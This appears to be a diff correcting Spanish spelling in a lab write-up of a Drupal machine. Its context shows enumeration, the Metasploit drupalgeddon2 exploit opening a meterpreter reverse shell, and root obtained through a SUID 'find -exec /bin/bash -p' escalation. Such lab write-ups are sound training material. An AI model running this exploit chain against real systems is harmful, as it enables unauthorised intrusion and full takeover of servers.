@@ -55,9 +55,9 @@ Host Exposure Summary
 ✓ Completed scan in 647ms | hosts: 1 | open ports: 1
 ```
 
-Solo esta expuesto el puerto `80` para servir web mediante `apache`, veamos que nos encontramos.
+Solo está expuesto el puerto `80` para servir web mediante `apache`, veamos qué nos encontramos.
 
-Lo primero que nos encontramos es la pagina por defecto de **Apache**, tendremos que enumerar directorios para que contra que nos enfrentamos.
+Lo primero que nos encontramos es la página por defecto de **Apache**, tendremos que enumerar directorios para ver contra qué nos enfrentamos.
 
 ```bash
  gobuster dir -u http://$TARGET/ -w /usr/share/seclists/Discovery/Web-Content/DirBuster-2007_directory-list-2.3-medium.txt -x html,php,txt,js
@@ -84,7 +84,7 @@ Finished
 ===============================================================
 ```
 
-Parece que estamos antes una web con el `cms` de `Drupal` así que vamos a comprobarlo con alguna herramienta.
+Parece que estamos ante una web con el `cms` de `Drupal` así que vamos a comprobarlo con alguna herramienta.
 
 ```bash
  whatweb http://$TARGET/drupal/
@@ -96,7 +96,7 @@ De esta enumeración sacamos:
 - Drupal 8
 - PHP 7.2.3
 
-Necesitamos ser un poco mas exactos con la versión de `Drupal` para así poder afinar la búsqueda de una vulnerabilidad o exploit.
+Necesitamos ser un poco más exactos con la versión de `Drupal` para así poder afinar la búsqueda de una vulnerabilidad o exploit.
 
 Vamos a usar la herramienta `Metasploit Framework` para esta ocasión.
 
@@ -155,9 +155,9 @@ lhost => 172.17.0.1
 
 Con estos parámetros configurados ya estamos listos para lanzar el `exploit`.
 
-> [!note] Cabe destacar en parámetro `TARGETURI` ya que determina donde se encuentra **Drupal** ya que por defecto esta designado como `/`.
+> [!note] Cabe destacar el parámetro `TARGETURI` ya que determina dónde se encuentra **Drupal** ya que por defecto está designado como `/`.
 
-Ahora usaremos el comando `exploit` para ejecutar y esperar a que nos proporcione una `revershell`.
+Ahora usaremos el comando `exploit` para ejecutar y esperar a que nos proporcione una `reverse shell`.
 
 ```bash
 msf exploit(unix/webapp/drupal_drupalgeddon2) > exploit
@@ -170,7 +170,7 @@ msf exploit(unix/webapp/drupal_drupalgeddon2) > exploit
 meterpreter > 
 ```
 
-Como podemos ver ya tenemos una consola en la maquina objetivo aprovechando `Drupalgeddon 2` que es una vulnerabilidad que afecta a este `cms` desde hace tiempo.
+Como podemos ver ya tenemos una consola en la máquina objetivo aprovechando `Drupalgeddon 2` que es una vulnerabilidad que afecta a este `cms` desde hace tiempo.
 
 ```bash
 meterpreter > shell
@@ -211,7 +211,7 @@ $settings['hash_salt'] = 'uBEGMYLcuSjIMRM1pENikjlmbYFEryEyQQ9RqyCpqk36iElxl8I0yZ
 
 Parece que no encontramos nada interesante por este lado.
 
-Pondremos la terminal un poco mas interactiva.
+Pondremos la terminal un poco más interactiva.
 
 ```bash
 /bin/bash -i
@@ -255,7 +255,7 @@ find / -perm -4000 2>/dev/null
 /usr/bin/sudo
 ```
 
-Parece que el propio `find` sera nuestra puerta de acceso a `root`, veamos que dice [GTFOBins](https://gtfobins.org/gtfobins/find/).
+Parece que el propio `find` será nuestra puerta de acceso a `root`, veamos qué dice [GTFOBins](https://gtfobins.org/gtfobins/find/).
 
 ```bash
 www-data@690ec50a3ec6:/var/www/html/drupal$ find . -exec /bin/bash -p \; -quit
@@ -268,4 +268,4 @@ cat /root/secretitomaximo.txt
 nobodycanfindthispasswordrootrocks
 ```
 
-Y con esto hemos terminado este laboratorio de `Drupal` que ha sido bastante fácil la verdad, pero siempre hay que indagar y buscar antes de dar por echo un descubrimiento o ir directamente al grano, nunca se sabe lo que uno puede encontrar.
+Y con esto hemos terminado este laboratorio de `Drupal` que ha sido bastante fácil la verdad, pero siempre hay que indagar y buscar antes de dar por hecho un descubrimiento o ir directamente al grano, nunca se sabe lo que uno puede encontrar.
